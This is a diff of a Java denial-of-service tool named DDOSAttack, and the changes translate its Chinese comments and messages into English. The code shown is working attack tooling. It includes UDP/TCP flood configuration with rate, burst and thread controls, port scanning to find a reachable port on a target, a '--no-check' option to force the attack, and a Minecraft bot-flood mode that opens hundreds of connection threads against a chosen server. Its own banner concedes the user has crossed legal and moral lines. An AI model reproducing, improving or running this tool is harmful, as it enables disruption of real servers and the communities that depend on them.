@@ -12,7 +12,7 @@ import java.util.concurrent.atomic.LongAdder;
 
 class DDOSAttack {
 
-    // ==================== 常量 ====================
+    // ==================== Constants ====================
     static final int IP_HEADER_LEN = 20;
     static final int UDP_HEADER_LEN = 8;
     static final int TCP_HEADER_LEN = 20;
@@ -30,7 +30,7 @@ class DDOSAttack {
         993, 995, 3306, 5432, 3389, 5900
     };
 
-    // ==================== 配置 ====================
+    // ==================== Config ====================
     static class Config {
         String targetIP;
         int targetPort;
@@ -57,7 +57,7 @@ class DDOSAttack {
         int totalWireBytes;
     }
 
-    // ==================== 统计 ====================
+    // ==================== Stats ====================
     static class Stats {
         final LongAdder sent = new LongAdder();
         final LongAdder bytesSent = new LongAdder();
@@ -115,7 +115,7 @@ class DDOSAttack {
         }
     }
 
-    // ==================== 错误限流器 ====================
+    // ==================== Error Rate Limiter ====================
     static class ErrorRateLimiter {
         final int maxPerSec;
         long windowStart;
@@ -144,7 +144,7 @@ class DDOSAttack {
         synchronized long suppressed() { return suppressed; }
     }
 
-    // ==================== 全局限速器 ====================
+    // ==================== Global Rate Limiter ====================
     static class GlobalRateLimiter {
         final double tokensPerSecond;
         final double maxTokens;
@@ -156,7 +156,7 @@ class DDOSAttack {
             if (secondsPerBurst > 0 && burstSize > 0) {
                 double tps = burstSize / secondsPerBurst;
                 if (tps < 0.001) {
-                    System.err.println("[!] rateLimit 过大，tokensPerSecond 已下探到 0.001");
+                    System.err.println("[!] rateLimit too large, tokensPerSecond floored to 0.001");
                     tps = 0.001;
                 }
                 this.tokensPerSecond = tps;
@@ -209,7 +209,7 @@ class DDOSAttack {
         }
     }
 
-    // ==================== 日志 ====================
+    // ==================== Logger ====================
     static class Logger {
         final PrintWriter fp;
         final Object lock = new Object();
@@ -220,7 +220,7 @@ class DDOSAttack {
                 try {
                     w = new PrintWriter(new FileWriter(path, true));
                 } catch (IOException e) {
-                    System.err.println("[!] 无法打开日志文件: " + e.getMessage());
+                    System.err.println("[!] Cannot open log file: " + e.getMessage());
                 }
             }
             this.fp = w;
@@ -247,7 +247,7 @@ class DDOSAttack {
         }
     }
 
-    // ==================== 探测结果 ====================
+    // ==================== Probe Result ====================
     static class ProbeResult {
         boolean tcpReachable = false;
         boolean tcpRefused = false;
@@ -266,34 +266,34 @@ class DDOSAttack {
         }
     }
 
-    // ==================== 端口探测 ====================
+    // ==================== Port Probing ====================
     static ProbeResult probeTarget(String ip, int port, boolean tcpMode, Logger logger) {
         ProbeResult r = new ProbeResult();
 
         try (Socket s = new Socket()) {
             s.connect(new InetSocketAddress(ip, port), TCP_PROBE_TIMEOUT_MS);
             r.tcpReachable = true;
-            r.tcpDetail = "TCP 连接成功";
+            r.tcpDetail = "TCP connection succeeded";
         } catch (SocketTimeoutException e) {
-            r.tcpDetail = "TCP 超时 (" + TCP_PROBE_TIMEOUT_MS + "ms)";
+            r.tcpDetail = "TCP timeout (" + TCP_PROBE_TIMEOUT_MS + "ms)";
         } catch (ConnectException e) {
             r.tcpRefused = true;
-            r.tcpDetail = "TCP 拒绝: " + (e.getMessage() != null ? e.getMessage() : "连接被拒绝");
+            r.tcpDetail = "TCP refused: " + (e.getMessage() != null ? e.getMessage() : "connection refused");
         } catch (Exception e) {
-            r.tcpDetail = "TCP 错误: " + e.getClass().getSimpleName()
+            r.tcpDetail = "TCP error: " + e.getClass().getSimpleName()
                     + " (" + e.getMessage() + ")";
         }
 
         if (tcpMode) {
             if (r.tcpRefused) {
                 r.udpReachable = Boolean.FALSE;
-                r.udpDetail = "跳过 (TCP 模式，TCP 已拒绝)";
+                r.udpDetail = "Skipped (TCP mode, TCP refused)";
             }
             return r;
         }
 
         if (r.tcpReachable) {
-            r.udpDetail = "跳过 (TCP 已可达)";
+            r.udpDetail = "Skipped (TCP already reachable)";
             return r;
         }
 
@@ -307,39 +307,39 @@ class DDOSAttack {
             try {
                 ds.receive(resp);
                 r.udpReachable = Boolean.TRUE;
-                r.udpDetail = "UDP 收到 " + resp.getLength() + " 字节响应";
+                r.udpDetail = "UDP received " + resp.getLength() + " byte response";
             } catch (SocketTimeoutException te) {
                 r.udpReachable = null;
-                r.udpDetail = "UDP 无响应 (可能开放但不响应，或被过滤)";
+                r.udpDetail = "UDP no response (may be open but silent, or filtered)";
             } catch (SocketException se) {
                 r.udpReachable = Boolean.FALSE;
                 String m = se.getMessage();
-                r.udpDetail = "UDP ICMP 不可达: " + (m != null ? m : "无消息 (Windows ICMP)");
+                r.udpDetail = "UDP ICMP unreachable: " + (m != null ? m : "no message (Windows ICMP)");
             }
         } catch (UnknownHostException e) {
-            r.udpDetail = "UDP 未知主机: " + e.getMessage();
+            r.udpDetail = "UDP unknown host: " + e.getMessage();
         } catch (SocketException e) {
-            r.udpDetail = "UDP socket 初始化失败: " + e.getMessage();
+            r.udpDetail = "UDP socket init failed: " + e.getMessage();
         } catch (IOException e) {
-            r.udpDetail = "UDP IO 异常: " + e.getMessage();
+            r.udpDetail = "UDP IO error: " + e.getMessage();
         }
 
         return r;
     }
 
     static void printProbeResult(ProbeResult r, Logger logger) {
-        logger.log("    TCP: " + (r.tcpReachable ? "开放" : (r.tcpRefused ? "拒绝" : "不可达"))
+        logger.log("    TCP: " + (r.tcpReachable ? "open" : (r.tcpRefused ? "refused" : "unreachable"))
                 + " (" + r.tcpDetail + ")");
         if (r.udpDetail != null && !r.udpDetail.isEmpty()) {
             String udpState;
-            if (Boolean.TRUE.equals(r.udpReachable)) udpState = "开放";
-            else if (Boolean.FALSE.equals(r.udpReachable)) udpState = "关闭 (ICMP)";
-            else udpState = "未知 (超时)";
+            if (Boolean.TRUE.equals(r.udpReachable)) udpState = "open";
+            else if (Boolean.FALSE.equals(r.udpReachable)) udpState = "closed (ICMP)";
+            else udpState = "unknown (timeout)";
             logger.log("    UDP: " + udpState + " (" + r.udpDetail + ")");
         }
     }
 
-    // ==================== 端口扫描 ====================
+    // ==================== Port Scanning ====================
     static boolean checkTcpPort(String ip, int port) {
         try (Socket s = new Socket()) {
             s.connect(new InetSocketAddress(ip, port), SCAN_PORT_TIMEOUT_MS);
@@ -356,34 +356,34 @@ class DDOSAttack {
 
         for (int i = 0; i < total; i++) {
             if (Thread.currentThread().isInterrupted()) {
-                logger.log("[!] 扫描被中断");
+                logger.log("[!] Scan interrupted");
                 return -1;
             }
             int p = ports[i];
 
             if (verbose || i % 500 == 0 || i == total - 1) {
-                logger.log("[>] 正在探测端口: " + p + " (" + (i + 1) + "/" + total + ")");
+                logger.log("[>] Probing port: " + p + " (" + (i + 1) + "/" + total + ")");
             }
 
             if (checkTcpPort(ip, p)) {
-                logger.log("[+] 发现开放端口: " + p);
+                logger.log("[+] Found open port: " + p);
                 return p;
             }
         }
         long elapsed = System.currentTimeMillis() - startTime;
-        logger.log("[!] 扫描完成，未发现开放端口（耗时 " + (elapsed / 1000.0) + " 秒）");
+        logger.log("[!] Scan complete, no open ports found (took " + (elapsed / 1000.0) + " s)");
         return -1;
     }
 
     static int promptAndScan(String ip, Logger logger, BufferedReader reader) {
         while (true) {
             logger.log("");
-            logger.log("[?] 请选择扫描模式：");
-            logger.log("[*] 1. 快速扫描 (常用端口)");
-            logger.log("[*] 2. 全端口扫描 (1-65535，耗时较长)");
-            logger.log("[*] 3. 自定义范围");
+            logger.log("[?] Select scan mode:");
+            logger.log("[*] 1. Quick scan (common ports)");
+            logger.log("[*] 2. Full port scan (1-65535, slow)");
+            logger.log("[*] 3. Custom range");
 
-            System.out.print("[?] 请输入选项 (1/2/3): ");
+            System.out.print("[?] Enter option (1/2/3): ");
             System.out.flush();
             String line;
             try {
@@ -397,55 +397,55 @@ class DDOSAttack {
             int[] ports = null;
             if ("1".equals(line)) {
                 ports = QUICK_SCAN_PORTS;
-                logger.log("[>] 扫描范围: 快速扫描（" + QUICK_SCAN_PORTS.length + " 个常用端口）");
+                logger.log("[>] Scan range: quick scan (" + QUICK_SCAN_PORTS.length + " common ports)");
             } else if ("2".equals(line)) {
                 ports = new int[65535];
                 for (int i = 0; i < 65535; i++) ports[i] = i + 1;
-                logger.log("[>] 扫描范围: 全端口 1-65535（可能需要几小时）");
+                logger.log("[>] Scan range: full ports 1-65535 (may take hours)");
             } else if ("3".equals(line)) {
                 try {
-                    System.out.print("[?] 起始端口: ");
+                    System.out.print("[?] Start port: ");
                     System.out.flush();
                     String s = reader.readLine();
                     if (s == null) return -1;
                     int start = Integer.parseInt(s.trim());
 
-                    System.out.print("[?] 结束端口: ");
+                    System.out.print("[?] End port: ");
                     System.out.flush();
                     String e = reader.readLine();
                     if (e == null) return -1;
                     int end = Integer.parseInt(e.trim());
 
                     if (start < 1 || end > 65535 || start > end) {
-                        logger.log("[!] 端口范围无效，请重新输入");
+                        logger.log("[!] Invalid port range, please retry");
                         continue;
                     }
                     ports = new int[end - start + 1];
                     for (int i = 0; i < ports.length; i++) ports[i] = start + i;
-                    logger.log("[>] 扫描范围: " + start + "-" + end + "（" + ports.length + " 个端口）");
+                    logger.log("[>] Scan range: " + start + "-" + end + " (" + ports.length + " ports)");
                 } catch (NumberFormatException ex) {
-                    logger.log("[!] 输入无效，请重新输入");
+                    logger.log("[!] Invalid input, please retry");
                     continue;
                 } catch (IOException ex) {
                     return -1;
                 }
             } else {
-                logger.log("[!] 请输入 1、2 或 3");
+                logger.log("[!] Please enter 1, 2 or 3");
                 continue;
             }
 
-            logger.log("[>] 正在扫描端口 " + ports[0] + "-" + ports[ports.length - 1] + "，请耐心等待...");
+            logger.log("[>] Scanning ports " + ports[0] + "-" + ports[ports.length - 1] + ", please wait...");
             return scanPorts(ip, ports, logger);
         }
     }
 
     static int interactiveResolvePort(String ip, int originalPort,
                                        Logger logger, BufferedReader reader) {
-        logger.log("[!] 目标端口 " + originalPort + " 很可能已关闭或不可达。");
-        logger.log("    （TCP 拒绝，或 UDP ICMP 不可达）");
+        logger.log("[!] Target port " + originalPort + " is likely closed or unreachable.");
+        logger.log("    (TCP refused, or UDP ICMP unreachable)");
 
         while (true) {
-            System.out.print("[?] 是否启动端口扫描以寻找可用端口? (y/n): ");
+            System.out.print("[?] Start port scan to find an available port? (y/n): ");
             System.out.flush();
             String choice;
             try {
@@ -459,11 +459,11 @@ class DDOSAttack {
             if ("y".equals(choice) || "yes".equals(choice)) {
                 int found = promptAndScan(ip, logger, reader);
                 if (found > 0) {
-                    logger.log("[+] 将使用扫描发现的端口: " + found);
+                    logger.log("[+] Will use discovered port: " + found);
                     return found;
                 }
                 while (true) {
-                    System.out.print("[?] 是否使用原端口 " + originalPort + " 强制发送? (y/n): ");
+                    System.out.print("[?] Use original port " + originalPort + " and force send? (y/n): ");
                     System.out.flush();
                     String force;
                     try {
@@ -474,18 +474,18 @@ class DDOSAttack {
                     if (force == null) return -1;
                     force = force.trim().toLowerCase();
                     if ("y".equals(force) || "yes".equals(force)) {
-                        logger.log("[*] 将使用原端口 " + originalPort + " 强制发送");
+                        logger.log("[*] Will use original port " + originalPort + " and force send");
                         return originalPort;
                     } else if ("n".equals(force) || "no".equals(force)) {
-                        logger.log("[>] 用户取消");
+                        logger.log("[>] User cancelled");
                         return -1;
                     } else {
-                        logger.log("[!] 请输入 y 或 n");
+                        logger.log("[!] Please enter y or n");
                     }
                 }
             } else if ("n".equals(choice) || "no".equals(choice)) {
                 while (true) {
-                    System.out.print("[?] 是否使用原端口 " + originalPort + " 强制发送? (y/n): ");
+                    System.out.print("[?] Use original port " + originalPort + " and force send? (y/n): ");
                     System.out.flush();
                     String force;
                     try {
@@ -496,24 +496,24 @@ class DDOSAttack {
                     if (force == null) return -1;
                     force = force.trim().toLowerCase();
                     if ("y".equals(force) || "yes".equals(force)) {
-                        logger.log("[*] 将使用原端口 " + originalPort + " 强制发送");
+                        logger.log("[*] Will use original port " + originalPort + " and force send");
                         return originalPort;
                     } else if ("n".equals(force) || "no".equals(force)) {
-                        logger.log("[>] 用户取消");
+                        logger.log("[>] User cancelled");
                         return -1;
                     } else {
-                        logger.log("[!] 请输入 y 或 n");
+                        logger.log("[!] Please enter y or n");
                     }
                 }
             } else {
-                logger.log("[!] 请输入 y 或 n");
+                logger.log("[!] Please enter y or n");
             }
         }
     }
 
-    // ==================== 主函数（分发） ====================
+    // ==================== Main (dispatch) ====================
     public static void main(String[] args) throws Exception {
-        // 1. 检测 --minecraft / --mc
+        // 1. Detect --minecraft / --mc
         for (String a : args) {
             if ("--minecraft".equals(a) || "--mc".equals(a)) {
                 runMinecraftMode();
@@ -521,7 +521,7 @@ class DDOSAttack {
             }
         }
 
-        // 2. 检测 -h / --help
+        // 2. Detect -h / --help
         for (String a : args) {
             if ("-h".equals(a) || "--help".equals(a)) {
                 printUsage();
@@ -529,7 +529,7 @@ class DDOSAttack {
             }
         }
 
-        // 3. 尝试静默解析参数（不打印错误）
+        // 3. Try silent arg parse (no error printing)
         Config cfg = new Config();
         boolean ok;
         PrintStream origErr = System.err;
@@ -540,16 +540,16 @@ class DDOSAttack {
             System.setErr(origErr);
         }
 
-        // 4. 参数不完整/无效 → 启动图形界面（Minecraft 模式）
+        // 4. Args incomplete/invalid -> launch Minecraft GUI mode
         if (!ok) {
             runMinecraftMode();
             return;
         }
 
-        // 5. 参数完整 → 走 UDP/TCP 洪水
+        // 5. Args complete -> run UDP/TCP flood
         finalizeConfig(cfg);
         if (cfg.totalPackets <= 0) {
-            System.err.println("[!] 最终化后流量太小");
+            System.err.println("[!] Traffic too small after finalization");
             System.exit(1);
         }
 
@@ -559,7 +559,7 @@ class DDOSAttack {
         if (cfg.bindLocal) {
             localAddresses = enumerateLocalAddresses();
             if (localAddresses.isEmpty()) {
-                logger.err("[!] 无可用本地地址，--bind-local 已禁用");
+                logger.err("[!] No local addresses available, --bind-local disabled");
                 cfg.bindLocal = false;
             }
         }
@@ -578,23 +578,23 @@ class DDOSAttack {
         printSummary(cfg, logger);
 
         if (cfg.noCheck) {
-            logger.log("[*] 已跳过端口探测 (--no-check)");
+            logger.log("[*] Skipped port probe (--no-check)");
         } else {
-            logger.log("[*] 正在探测目标 " + cfg.targetIP + ":" + cfg.targetPort + " ...");
+            logger.log("[*] Probing target " + cfg.targetIP + ":" + cfg.targetPort + " ...");
             ProbeResult probe = probeTarget(cfg.targetIP, cfg.targetPort, cfg.useTcp, logger);
             printProbeResult(probe, logger);
 
             if (probe.definitelyInvalid()) {
                 if (cfg.strictCheck) {
-                    logger.err("[!] --strict-check: 目标端口确认不可达，退出。");
-                    logger.err("    使用 --no-check 可跳过探测并强制攻击。");
+                    logger.err("[!] --strict-check: target port confirmed unreachable, exiting.");
+                    logger.err("    Use --no-check to skip probing and force attack.");
                     logger.close();
                     System.exit(1);
                 }
                 if (System.console() == null) {
-                    logger.err("[!] 目标端口确认不可达，且无 TTY 无法交互扫描。");
-                    logger.err("    - 加 --no-check 跳过探测并强制攻击");
-                    logger.err("    - 或加 --strict-check 明确要求探测失败即退出");
+                    logger.err("[!] Target port confirmed unreachable, and no TTY for interactive scan.");
+                    logger.err("    - Add --no-check to skip probing and force attack");
+                    logger.err("    - Or add --strict-check to explicitly exit when probe fails");
                     logger.close();
                     System.exit(1);
                 }
@@ -606,17 +606,17 @@ class DDOSAttack {
                     return;
                 }
                 cfg.targetPort = resolved;
-                logger.log("[+] 最终使用目标端口: " + cfg.targetPort);
+                logger.log("[+] Final target port: " + cfg.targetPort);
             } else if (!probe.likelyReachable()) {
-                logger.log("[!] 警告: 目标未响应 TCP/UDP 探测（ICMP 可能被防火墙拦截）。");
-                logger.log("    继续执行...");
+                logger.log("[!] Warning: target did not respond to TCP/UDP probe (ICMP may be filtered by firewall).");
+                logger.log("    Continuing...");
             } else {
-                logger.log("[+] 目标可达。");
+                logger.log("[+] Target reachable.");
             }
         }
 
         if (!confirmAttack(cfg, logger)) {
-            logger.log("[>] 用户取消");
+            logger.log("[>] User cancelled");
             logger.close();
             return;
         }
@@ -634,7 +634,7 @@ class DDOSAttack {
     }
 
     // ====================================================================
-    // ==================== Minecraft 假人攻击模式 ====================
+    // ==================== Minecraft Bot Attack Mode ====================
     // ====================================================================
 
     static final int MC_PROTOCOL_VERSION = 757;   // 1.18.1
@@ -665,7 +665,7 @@ class DDOSAttack {
         } catch (Exception ignored) {}
     }
 
-    // 调用 figlet，返回 true 表示成功
+    // Calls figlet, returns true on success
     static boolean runFiglet(String text) {
         try {
             Process p = new ProcessBuilder("figlet", text).start();
@@ -682,10 +682,10 @@ class DDOSAttack {
         }
     }
 
-    // ==================== 图形界面（v1.6.4：[Y/N] 在 ASCII 之后、Figlet 之前） ====================
-    // 返回 true = 继续，false = 取消或 EOF
+    // ==================== GUI banner (v1.6.4: [Y/N] is after ASCII, before Figlet) ====================
+    // Returns true = continue, false = cancel or EOF
     static boolean showMinecraftBanner() {
-        // ---------- 1. MMM 横幅 + 严重警告 ----------
+        // ---------- 1. MMM banner + severe warning ----------
         clearScreen();
         System.out.println("MMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMM   Sucodesu");
         System.out.println("M       MMM M       MMM MMM     MMM MM       MM   Sucodesu");
@@ -695,13 +695,13 @@ class DDOSAttack {
         System.out.println("M  MMMM   M M  MMMM   M M   MMM   M M   MMM   M   Sucodesu");
         System.out.println("M        MM M        MM MMM     MMM MM       MM   Sucodesu");
         System.out.println("MMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMM   Sucodesu");
-        System.out.println("========================= 严重警告 =========================");
-        System.out.println("你已经触碰到了法律底线和道德边界，请立即退出，或等待3秒");
+        System.out.println("========================= SEVERE WARNING ==================");
+        System.out.println("You have crossed the legal and moral boundaries. ");
         System.out.println("===========================================================");
 
-        // ---------- 2. [Y/N] 确认 ----------
+        // ---------- 2. [Y/N] confirmation ----------
         while (true) {
-            System.out.print("[?] 是否继续? [Y/N]: ");
+            System.out.print("[?] Continue? [Y/N]: ");
             System.out.flush();
             String line;
             try {
@@ -714,14 +714,14 @@ class DDOSAttack {
             if (line.equals("y") || line.equals("yes")) {
                 break;
             } else if (line.equals("n") || line.equals("no")) {
-                System.out.println("[>] 用户取消。");
+                System.out.println("[>] User cancelled.");
                 return false;
             } else {
-                System.out.println("[!] 请输入 Y 或 N。");
+                System.out.println("[!] Please enter Y or N.");
             }
         }
 
-        // ---------- 3. 清屏后尝试 Figlet（可用则 Figlet，不可用则 ASCII 降级） ----------
+        // ---------- 3. Clear screen, try Figlet (use Figlet if available, else ASCII fallback) ----------
         clearScreen();
         if (!runFiglet("DDOS-Attack")) {
             System.out.println(" ____  ____   ___  ____          _   _   _             _     ");
@@ -731,7 +731,7 @@ class DDOSAttack {
             System.out.println("|____/|____/ \\___/|____/     /_/   \\_\\__|\\__\\__,_|\\___|_|\\_\\ ");
         }
 
-        // ---------- 4. 分隔线 + Author/GitHub + MC 标题 ----------
+        // ---------- 4. Separator + Author/GitHub + MC title ----------
         System.out.println("==================================================================");
         System.out.println("Author  : Su-StackTrace");
         System.out.println("GitHub  : https://github.com/BC-809/DDoS-Attack_t3g85hxb670.git");
@@ -756,12 +756,12 @@ class DDOSAttack {
             try {
                 int v = Integer.parseInt(s);
                 if (v < min || v > max) {
-                    System.out.println("[!] 数值必须在 " + min + " 到 " + max + " 之间。");
+                    System.out.println("[!] Value must be between " + min + " and " + max + ".");
                     continue;
                 }
                 return v;
             } catch (NumberFormatException e) {
-                System.out.println("[!] 请输入有效整数。");
+                System.out.println("[!] Please enter a valid integer.");
             }
         }
     }
@@ -774,12 +774,12 @@ class DDOSAttack {
             try {
                 double v = Double.parseDouble(s);
                 if (v <= min) {
-                    System.out.println("[!] 数值必须大于 " + min + "。");
+                    System.out.println("[!] Value must be greater than " + min + ".");
                     continue;
                 }
                 return v;
             } catch (NumberFormatException e) {
-                System.out.println("[!] 请输入有效数字。");
+                System.out.println("[!] Please enter a valid number.");
             }
         }
     }
@@ -794,21 +794,21 @@ class DDOSAttack {
             try {
                 port = Integer.parseInt(addrStr.substring(idx + 1));
             } catch (NumberFormatException e) {
-                throw new Exception("端口格式错误，请使用 域名:端口 的格式。");
+                throw new Exception("Invalid port format, use host:port format.");
             }
         } else {
             host = addrStr;
         }
 
         if (port < 1 || port > 65535) {
-            throw new Exception("端口必须在 1-65535 之间。");
+            throw new Exception("Port must be between 1-65535.");
         }
 
         InetAddress addr;
         try {
             addr = InetAddress.getByName(host);
         } catch (UnknownHostException e) {
-            throw new Exception("域名解析失败: " + e.getMessage());
+            throw new Exception("DNS resolution failed: " + e.getMessage());
         }
 
         MCAddr mc = new MCAddr();
@@ -920,56 +920,56 @@ class DDOSAttack {
 
         MCAddr target = null;
         while (target == null) {
-            String addrStr = mcPrompt("[?] 目标服务器地址 (例如 play.example.com:25565): ");
+            String addrStr = mcPrompt("[?] Target server address (e.g. play.example.com:25565): ");
             addrStr = addrStr.trim();
             if (addrStr.isEmpty()) {
-                System.out.println("[!] 地址不能为空。");
+                System.out.println("[!] Address cannot be empty.");
                 continue;
             }
             try {
                 target = parseMCAddr(addrStr);
-                System.out.println("[>] 解析成功: " + target.host + " -> "
+                System.out.println("[>] Resolved: " + target.host + " -> "
                         + target.ip + ":" + target.port);
             } catch (Exception e) {
                 System.out.println("[!] " + e.getMessage());
             }
         }
 
-        int threadsCount = mcPromptInt("[?] 攻击线程数 (建议 100-500): ", 1, 10000);
-        double duration = mcPromptDouble("[?] 攻击持续时间 (秒): ", 0, null);
+        int threadsCount = mcPromptInt("[?] Attack thread count (recommended 100-500): ", 1, 10000);
+        double duration = mcPromptDouble("[?] Attack duration (seconds): ", 0, null);
         double connRate = mcPromptDouble(
-                "[?] 每线程每秒连接数 (默认 10.0): ", 0, 10.0);
+                "[?] Connections per thread per second (default 10.0): ", 0, 10.0);
 
         System.out.println();
-        System.out.println("[*] 攻击目标: " + target.host + " ("
+        System.out.println("[*] Target: " + target.host + " ("
                 + target.ip + ":" + target.port + ")");
-        System.out.println("[*] 线程数: " + threadsCount);
-        System.out.println("[*] 持续时间: " + duration + " 秒");
-        System.out.println("[*] 每线程每秒连接数: " + connRate);
+        System.out.println("[*] Threads: " + threadsCount);
+        System.out.println("[*] Duration: " + duration + " seconds");
+        System.out.println("[*] Connections per thread per second: " + connRate);
 
         System.out.println();
-        System.out.println("[!] 最后警告：你即将对目标 Minecraft 服务器发动假人攻击。");
+        System.out.println("[!] Final warning: you are about to launch a bot attack on the target Minecraft server.");
         while (true) {
             String confirm = mcPrompt(
-                    "[?] 请确认这是你拥有合法授权的服务器 (yes/no): ");
+                    "[?] Confirm this is a server you are legally authorized to test (yes/no): ");
             confirm = confirm.trim().toLowerCase();
             if (confirm.equals("yes")) break;
             if (confirm.equals("no")) {
-                System.out.println("[>] 用户取消。");
+                System.out.println("[>] User cancelled.");
                 return;
             }
-            System.out.println("[!] 请输入 yes 或 no。");
+            System.out.println("[!] Please enter yes or no.");
         }
 
         System.out.println();
-        System.out.println("[>] 正在启动 " + threadsCount + " 个攻击线程...");
+        System.out.println("[>] Launching " + threadsCount + " attack threads...");
 
         final MinecraftStats mcStats = new MinecraftStats();
         final AtomicBoolean stop = new AtomicBoolean(false);
 
         Runtime.getRuntime().addShutdownHook(new Thread(() -> {
             stop.set(true);
-            System.out.println("\n[!] 收到中断信号。");
+            System.out.println("\n[!] Interrupt signal received.");
         }));
 
         Thread[] workers = new Thread[threadsCount];
@@ -981,8 +981,8 @@ class DDOSAttack {
             workers[i].start();
         }
 
-        System.out.println("[>] 攻击已开始，持续 " + duration
-                + " 秒。按 Ctrl+C 提前停止...");
+        System.out.println("[>] Attack started, duration " + duration
+                + " seconds. Press Ctrl+C to stop early...");
 
         long startTime = System.currentTimeMillis();
         long endTime = startTime + (long)(duration * 1000);
@@ -998,7 +998,7 @@ class DDOSAttack {
                     long s = mcStats.success.sum();
                     long f = mcStats.failed.sum();
                     long b = mcStats.bytes.sum();
-                    System.out.printf("[>] 已运行 %ds | 成功: %d | 失败: %d | 数据: %.1f KB%n",
+                    System.out.printf("[>] Elapsed %ds | Success: %d | Failed: %d | Data: %.1f KB%n",
                             elapsed, s, f, b / 1024.0);
                     nextReportTime = now + 5000;
                 }
@@ -1007,7 +1007,7 @@ class DDOSAttack {
         } catch (InterruptedException ignored) {}
 
         stop.set(true);
-        System.out.println("[>] 正在等待所有线程退出...");
+        System.out.println("[>] Waiting for all threads to exit...");
         for (Thread t : workers) {
             try { t.join(2000); } catch (InterruptedException ignored) {}
         }
@@ -1017,13 +1017,13 @@ class DDOSAttack {
         long f = mcStats.failed.sum();
         long b = mcStats.bytes.sum();
         System.out.println();
-        System.out.printf("[>] 攻击结束。总连接尝试: %d | 成功: %d | 失败: %d | "
-                        + "数据: %.1f KB | 耗时: %.2fs%n",
+        System.out.printf("[>] Attack finished. Total connection attempts: %d | Success: %d | Failed: %d | "
+                        + "Data: %.1f KB | Elapsed: %.2fs%n",
                 s + f, s, f, b / 1024.0, elapsed / 1000.0);
     }
 
     // ====================================================================
-    // ==================== 原有 UDP/TCP 模式代码 ====================
+    // ==================== Original UDP/TCP Mode Code ====================
     // ====================================================================
 
     static final Set<String> NEGATIVE_VALUE_OPTIONS = new HashSet<>(Arrays.asList(
@@ -1035,7 +1035,7 @@ class DDOSAttack {
         for (int i = 0; i < args.length; i++) {
             String arg = args[i];
             if (!arg.startsWith("-")) {
-                System.err.println("[!] 意外参数: " + arg);
+                System.err.println("[!] Unexpected argument: " + arg);
                 return false;
             }
             if (arg.startsWith("--") && arg.contains("=")) {
@@ -1050,7 +1050,7 @@ class DDOSAttack {
                 params.put(arg, args[i + 1]);
                 i++;
             } else if (isLong) {
-                System.err.println("[!] " + arg + " 缺少参数值");
+                System.err.println("[!] " + arg + " missing argument value");
                 return false;
             } else {
                 params.put(arg, "true");
@@ -1064,45 +1064,45 @@ class DDOSAttack {
 
         cfg.targetIP = params.getOrDefault("-t", params.get("--target"));
         if (cfg.targetIP == null) {
-            System.err.println("[!] 缺少 -t/--target");
+            System.err.println("[!] Missing -t/--target");
             return false;
         }
         try {
             InetAddress.getByName(cfg.targetIP);
         } catch (UnknownHostException e) {
-            System.err.println("[!] 无效目标 IP: " + cfg.targetIP);
+            System.err.println("[!] Invalid target IP: " + cfg.targetIP);
             return false;
         }
 
         String portStr = params.getOrDefault("-p", params.get("--port"));
         if (portStr == null) {
-            System.err.println("[!] 缺少 -p/--port");
+            System.err.println("[!] Missing -p/--port");
             return false;
         }
         try {
             cfg.targetPort = Integer.parseInt(portStr);
         } catch (NumberFormatException e) {
-            System.err.println("[!] 无效端口: " + portStr);
+            System.err.println("[!] Invalid port: " + portStr);
             return false;
         }
         if (cfg.targetPort < 1 || cfg.targetPort > 65535) {
-            System.err.println("[!] 端口超出范围: " + cfg.targetPort);
+            System.err.println("[!] Port out of range: " + cfg.targetPort);
             return false;
         }
 
         String gbStr = params.getOrDefault("-g", params.get("--gb"));
         if (gbStr == null) {
-            System.err.println("[!] 缺少 -g/--gb");
+            System.err.println("[!] Missing -g/--gb");
             return false;
         }
         try {
             cfg.gb = Double.parseDouble(gbStr);
         } catch (NumberFormatException e) {
-            System.err.println("[!] 无效 GB: " + gbStr);
+            System.err.println("[!] Invalid GB: " + gbStr);
             return false;
         }
         if (cfg.gb <= 0) {
-            System.err.println("[!] GB 必须 > 0");
+            System.err.println("[!] GB must be > 0");
             return false;
         }
 
@@ -1112,11 +1112,11 @@ class DDOSAttack {
         if (threadsStr != null) {
             try { cfg.numThreads = Integer.parseInt(threadsStr); }
             catch (NumberFormatException e) {
-                System.err.println("[!] 无效线程数: " + threadsStr);
+                System.err.println("[!] Invalid thread count: " + threadsStr);
                 return false;
             }
             if (cfg.numThreads < 1) {
-                System.err.println("[!] 线程数必须 >= 1");
+                System.err.println("[!] Thread count must be >= 1");
                 return false;
             }
         }
@@ -1125,11 +1125,11 @@ class DDOSAttack {
             String s = params.getOrDefault("-b", params.get("--burst"));
             try { cfg.burstSize = Integer.parseInt(s); }
             catch (NumberFormatException e) {
-                System.err.println("[!] 无效突发大小: " + s);
+                System.err.println("[!] Invalid burst size: " + s);
                 return false;
             }
             if (cfg.burstSize < 1) {
-                System.err.println("[!] 突发大小必须 >= 1");
+                System.err.println("[!] Burst size must be >= 1");
                 return false;
             }
         }
@@ -1138,11 +1138,11 @@ class DDOSAttack {
             String s = params.getOrDefault("-r", params.get("--rate"));
             try { cfg.rateLimit = Double.parseDouble(s); }
             catch (NumberFormatException e) {
-                System.err.println("[!] 无效速率: " + s);
+                System.err.println("[!] Invalid rate: " + s);
                 return false;
             }
             if (cfg.rateLimit < 0) {
-                System.err.println("[!] 速率必须 >= 0");
+                System.err.println("[!] Rate must be >= 0");
                 return false;
             }
         }
@@ -1151,11 +1151,11 @@ class DDOSAttack {
             String s = params.getOrDefault("-d", params.get("--duration"));
             try { cfg.duration = Integer.parseInt(s); }
             catch (NumberFormatException e) {
-                System.err.println("[!] 无效持续时间: " + s);
+                System.err.println("[!] Invalid duration: " + s);
                 return false;
             }
             if (cfg.duration < 0) {
-                System.err.println("[!] 持续时间必须 >= 0");
+                System.err.println("[!] Duration must be >= 0");
                 return false;
             }
         }
@@ -1164,11 +1164,11 @@ class DDOSAttack {
             String s = params.getOrDefault("-s", params.get("--src-port"));
             try { cfg.srcPortBase = Integer.parseInt(s); }
             catch (NumberFormatException e) {
-                System.err.println("[!] 无效源端口: " + s);
+                System.err.println("[!] Invalid source port: " + s);
                 return false;
             }
             if (cfg.srcPortBase != -1 && (cfg.srcPortBase < 1 || cfg.srcPortBase > 65535)) {
-                System.err.println("[!] 源端口必须为 -1 或 1-65535");
+                System.err.println("[!] Source port must be -1 or 1-65535");
                 return false;
             }
         }
@@ -1178,7 +1178,7 @@ class DDOSAttack {
             String s = params.get("--size");
